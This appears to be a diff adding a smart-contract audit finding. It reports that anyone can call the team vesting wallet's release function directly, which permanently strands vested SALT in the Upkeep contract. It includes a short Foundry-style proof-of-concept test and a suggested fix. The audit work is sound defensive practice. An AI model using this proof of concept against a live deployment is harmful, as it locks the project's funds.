@@ -1,0 +1,25 @@
+1. **`Upkeep.step11()` — `Upkeep.sol`, lines 1360–1368: external callers can strand team vesting funds.**
+
+   **Reason:** Although `step11()` has `onlySameContract`, anyone can directly invoke the team wallet’s `VestingWallet.release(address)` (lines 987–992). This transfers vested SALT to Upkeep and advances the wallet’s released accounting. Subsequent `step11()` calls forward only the newly releasable amount, permanently leaving the previously released SALT behind. No recovery function exists.
+
+   **PoC** — Foundry-style snippet using a funded deployment fixture; not executed:
+   ```solidity
+   vm.warp(teamVestingWallet.start() + teamVestingWallet.duration() + 1);
+
+   uint256 amount = teamVestingWallet.releasable(address(salt));
+   uint256 beforeBalance = salt.balanceOf(address(upkeep));
+   assertGt(amount, 0);
+
+   vm.prank(attacker);
+   teamVestingWallet.release(address(salt));
+
+   upkeep.performUpkeep();
+
+   assertEq(teamVestingWallet.releasable(address(salt)), 0);
+   assertEq(salt.balanceOf(address(upkeep)), beforeBalance + amount);
+   ```
+   Vesting has ended, so future upkeep calls cannot forward the stranded amount.
+
+   **Fix:** Forward accumulated vested SALT, including earlier releases, or restrict the custom team vesting wallet’s release function to Upkeep. OpenZeppelin’s permissionless release is intentional; the vulnerability is its integration here.
+
+`performUpkeep()` is intentionally permissionless; its public visibility alone is not an access-control issue.
